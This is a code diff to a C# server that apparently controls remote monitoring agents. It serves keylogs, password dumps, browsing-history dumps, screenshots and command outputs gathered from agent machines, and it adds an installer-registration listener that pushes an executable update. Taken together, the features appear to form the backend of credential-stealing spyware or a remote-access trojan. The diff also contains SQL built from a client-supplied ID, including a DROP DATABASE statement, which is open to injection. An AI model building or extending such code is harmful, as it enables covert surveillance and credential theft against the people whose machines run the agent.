@@ -24,6 +24,7 @@ using System.Reflection.PortableExecutable;
 using System.Runtime.Serialization.Json;
 using System.Security.Cryptography.X509Certificates;
 using System.Text;
+using System.Threading;
 using UsingProtobuf;
 using static System.Runtime.InteropServices.JavaScript.JSType;
 
@@ -121,42 +122,44 @@ internal class Program
                                     (int users, int agents) = PostgresAdminManagementUsage.GetUserAndAgentCount(postgres);
                                     net.SendEncryptedStringToServer("OVERALL_STATUS" + Protocol.Delimiters.Program + NewstVersion + Protocol.Delimiters.Program + users + Protocol.Delimiters.Program + agents);
                                     net.SendEncryptedStringToServer(PostgresAdminManagementUsage.GetAllUserAndTheAmoutOfAgentsConnected(postgres));
+
+                                    //net.SendHeavyEncryptedMessageFromBytes(Encod PostgresAdminManagementUsage.GetAllUserAndTheAmoutOfAgentsConnected(postgres))
                                     break;
                                 case "GIVE_BASIC_USER_INFO":
-                                    net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetBasicInfoById(postgres, RequestSplited[1]));
+                                    net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetBasicInfoById(postgres, RequestSplited[1]));
                                     break;
                                 case "GIVE_AGENT_LIST_INFO":
-                                    net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllAgents(postgres).ToByteArray());
+                                    net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllAgents(postgres).ToByteArray());
                                     break;
                                 case "GIVE_AGENT_INFO":
-                                    net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAgentByComputerId(RequestSplited[1]).ToByteArray());
+                                    net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAgentByComputerId(RequestSplited[1]).ToByteArray());
                                     break;
                                 case "GIVE_AGENT_CURRENT_RULE":
-                                    net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetLastRule(RequestSplited[1]).ToByteArray());
+                                    net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetLastRule(RequestSplited[1]).ToByteArray());
                                     break;
                                 case "GIVE_ALL":
                                     switch (RequestSplited[2])
                                     {
                                         case "MESSAGES":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllMessages(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllMessages(RequestSplited[1]).ToByteArray());
                                             break;
                                         case "KEYLOG":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllKeylogIntervals(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllKeylogIntervals(RequestSplited[1]).ToByteArray());
                                             break;
                                         case "PROCESS":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllProcessInfo(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllProcessInfo(RequestSplited[1]).ToByteArray());
                                             break;
                                         case "HISTORYDUMP":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllHistoryDumps(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllHistoryDumps(RequestSplited[1]).ToByteArray());
                                             break;
                                         case "PASSWORDDUMP":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllPasswordDumps(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllPasswordDumps(RequestSplited[1]).ToByteArray());
                                             break;
                                         case "SCREENSHOTS":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetAllScreenshots(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetAllScreenshots(RequestSplited[1]).ToByteArray());
                                             break;
                                         case "COMMANDS":
-                                            net.SendEncryptedLenAndBytesToServer(PostgresAdminManagementUsage.GetCommandOutputs(RequestSplited[1]).ToByteArray());
+                                            net.SendHeavyEncryptedMessageFromBytes(PostgresAdminManagementUsage.GetCommandOutputs(RequestSplited[1]).ToByteArray());
                                             break;
 
                                     }
@@ -203,7 +206,109 @@ internal class Program
             }
         }
     }
+    public static void InstallerAndConnectorToAgentThread()
+    {
+        // Testing puposes for now
+        Dictionary<string, string> OpenedAuthenticatedSessions = new Dictionary<string, string>();
+        // connection_code , ClientID
+        OpenedAuthenticatedSessions.Add("test", "6a18c53b5d484a26297bd6d78ca562b5");
 
+        Socket socket = new Socket(AddressFamily.InterNetwork, SocketType.Stream, ProtocolType.Tcp);
+        socket.SetSocketOption(SocketOptionLevel.Socket, SocketOptionName.ReuseAddress, true);
+        socket.Bind(new IPEndPoint(0, 8989));
+        while (true)
+        {
+            try
+            {
+                socket.Listen(1);
+                Socket sock = socket.Accept();
+                Net net = new Net(sock, ClientRSA.ManageAndGetSymmetricKeyExchange(sock));
+                while (net.IsOnline())
+                {
+                    string[] spliter = net.ReceiveDecryptedMessageToString().Split(Protocol.Delimiters.Program);
+                    if (spliter[0] == "CONFIRM_CONNECTION_FOR_INSTALLER")
+                    {
+                        Console.WriteLine("Received connection for installer with connection code: " + spliter[1]);
+                        if (OpenedAuthenticatedSessions.ContainsKey(spliter[1]))
+                        {
+                            net.SendEncryptedStringToServer("CONFIRM_CONNECTION");
+                            string connection_code = spliter[1];
+                            spliter = net.ReceiveDecryptedMessageToString().Split(Protocol.Delimiters.Program);
+                            if (spliter[0] == "CONFIRM_SPECIAL_ID_FOR_INSTALLER")
+                            {
+                                Console.WriteLine(spliter[0]);
+                                if (spliter[1] == OpenedAuthenticatedSessions[connection_code])
+                                {
+                                    Console.WriteLine(spliter[1]);
+                                    net.SendEncryptedStringToServer("CONFIRM_SPECIAL_ID");
+                                    spliter = net.ReceiveDecryptedMessageToString().Split(Protocol.Delimiters.Program);
+                                    if (spliter[0] == "CONNECT_COMPUTER_ID_TO_SPECIAL")
+                                    {
+                                        string computerId = spliter[1].ToLower();
+                                        try
+                                        {
+                                            ManagementDatabaseUsage.CreateDatabaseForAgent(computerId);
+                                            PostgresUsage test = AgentDatabaseUsage.SetupConnection(computerId);
+                                            AgentDatabaseUsage.CreateAgentDatabase(test);
+                                            test.CloseAll();
+                                            ManagementDatabaseUsage.ConnectClientwithComputer(OpenedAuthenticatedSessions[connection_code], computerId);
+                                            ManagementDatabaseUsage.InsertAgentData(computerId, OpenedAuthenticatedSessions[connection_code], "", false, false, NewstVersion, "", "");
+                                            Console.WriteLine("Computer ID " + computerId + " connected to user " + OpenedAuthenticatedSessions[connection_code] + " in database successfully.");
+                                            net.SendEncryptedStringToServer("CONFIRM_CONNECTION");
+                                            SendNewestAgentFile(net);
+                                            OpenedAuthenticatedSessions.Remove(connection_code);
+                                            break;
+                                        }
+                                        catch (Exception ex)
+                                        {
+                                            Console.WriteLine("Failed to connect computer ID to user in database.\n" + ex.ToString());
+                                            net.SendEncryptedStringToServer("FAILED_TO_CONNECT");
+                                            PostgresUsage manager = ManagementDatabaseUsage.SetupConnection();
+                                            manager.ExecuteWithOutOutput($"DELETE FROM agent_data WHERE computer_id = '{computerId}'");
+                                            manager.ExecuteWithOutOutput($"DELETE FROM connected_computer WHERE computer_id = '{computerId}'");
+                                            manager.ExecuteWithOutOutput($"DROP DATABASE d{computerId}");
+                                            manager.CloseAll();
+                                            break;
+                                        }
+                                    }
+                                    else
+                                    {
+                                        net.SendEncryptedStringToServer("INVALID_REQUEST");
+                                        break;
+                                    }
+                                }
+                                else
+                                {
+                                    net.SendEncryptedStringToServer("INVALID_SPECIAL_ID");
+                                    break;
+                                }
+                            }
+                            else
+                            {
+                                if (spliter[0] == "DECLINE_CONNECTION_FOR_INSTALLER")
+                                {
+                                    break;
+                                }
+                                else
+                                {
+                                    Console.WriteLine("Received connection for installer with invalid connection code. Closing connection.");
+                                    net.SendEncryptedStringToServer("INVALID_CONNECTION_CODE");
+                                }
+                            }
+                        }
+                        else
+                        {
+                            net.SendEncryptedStringToServer("INCORRECT_CONNECTION_FOR_INSTALLER");
+                        }
+                    }
+                }
+            }
+            catch (Exception ex)
+            {
+                Console.WriteLine("Something went wrong with InstallerAndConnectorToAgentThread\n" + ex.ToString());
+            }
+        }
+    }
 
     private static void Main(string[] args)
     {
@@ -213,6 +318,9 @@ internal class Program
         Thread tt = new Thread(() => CheckIfAgentsOnlineThread());
         tt.IsBackground = true;
         tt.Start();
+        Thread ttt = new Thread(() => InstallerAndConnectorToAgentThread());
+        ttt.IsBackground = true;
+        ttt.Start();
         while (true)
         {
             try
@@ -377,68 +485,9 @@ internal class Program
             {
                 Console.WriteLine("Client is outdated. Sending update...");
 
-                if (!Directory.Exists("Versions"))
-                {
-                    Console.WriteLine("Critical Error: Versions directory not found");
-                    net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.None);
-                    return;
-                }
-
-                string path = Path.Combine("Versions", NewstVersion, "AutoUpdate.exe");
-
-                if (!File.Exists(path))
-                {
-                    Console.WriteLine($"Critical Error: Version {NewstVersion} not found at {path}");
-                    net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.None);
-                    return;
-                }
-
                 try
                 {
-                    // Send update notification
-                    net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.Update);
-
-                    // Send file info
-                    FileInfo fileInfo = new FileInfo(path);
-                    string msg = $"{fileInfo.Length}{Protocol.Delimiters.Program}AutoUpdate.exe";
-                    net.SendEncryptedStringToServer(msg);
-
-                    Console.WriteLine($"Sending update: {fileInfo.Length / 1024}KB");
-
-                    Thread.Sleep(100);
-
-                    long totalSent = 0;
-                    int chunkCount = 0;
-
-                    using (FileStream fs = new FileStream(path, FileMode.Open, FileAccess.Read))
-                    {
-                        int ChunkSize = 4096 * 100;
-                        byte[] buffer = new byte[ChunkSize];
-                        int bytesRead;
-
-                        while ((bytesRead = fs.Read(buffer, 0, buffer.Length)) > 0)
-                        {
-                            chunkCount++;
-                            byte[] chunk = new byte[bytesRead];
-                            Array.Copy(buffer, chunk, bytesRead);
-                            net.SendEncryptedLenAndBytesToServer(chunk);
-
-                            totalSent += bytesRead;
-
-                            if (totalSent % 102400 < ChunkSize)
-                            {
-                                Console.WriteLine($"Progress: {totalSent / 1024}KB / {fileInfo.Length / 1024}KB sent...");
-                            }
-
-                            Thread.Sleep(2);
-                        }
-                    }
-                    
-                    Console.WriteLine("Sending EOF marker...");
-                    net.SendEncryptedStringToServer("0");
-
-                    Console.WriteLine($"Update sent successfully: {chunkCount} chunks, {totalSent / 1024}KB total");
-
+                    SendNewestAgentFile(net);
                     ServerFunction(sock, key);
                 }
                 catch (Exception ex)
@@ -451,6 +500,43 @@ internal class Program
         else
         {
             Console.WriteLine("Key Exchange Failed.");
+        }
+    }
+    public static void SendNewestAgentFile(Net net)
+    {
+        if (!Directory.Exists("Versions"))
+        {
+            Console.WriteLine("Critical Error: Versions directory not found");
+            net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.None);
+            return;
+        }
+
+        string path = Path.Combine("Versions", NewstVersion, "AutoUpdate.exe");
+        if (!File.Exists(path))
+        {
+            Console.WriteLine($"Critical Error: Version {NewstVersion} not found at {path}");
+            net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.None);
+            return;
+        }
+
+        try
+        {
+            net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.Update);
+
+            // Send file name so the receiver knows what to save it as
+            net.SendEncryptedStringToServer("AutoUpdate.exe");
+
+            byte[] fileBytes = File.ReadAllBytes(path);
+            Console.WriteLine($"Sending update: {fileBytes.Length / 1024}KB");
+
+            net.SendHeavyEncryptedMessageFromBytes(fileBytes);
+
+            Console.WriteLine("Update sent successfully.");
+        }
+        catch (Exception ex)
+        {
+            Console.WriteLine($"Error sending update: {ex.Message}");
+            Console.WriteLine($"Stack trace: {ex.StackTrace}");
         }
     }
 }
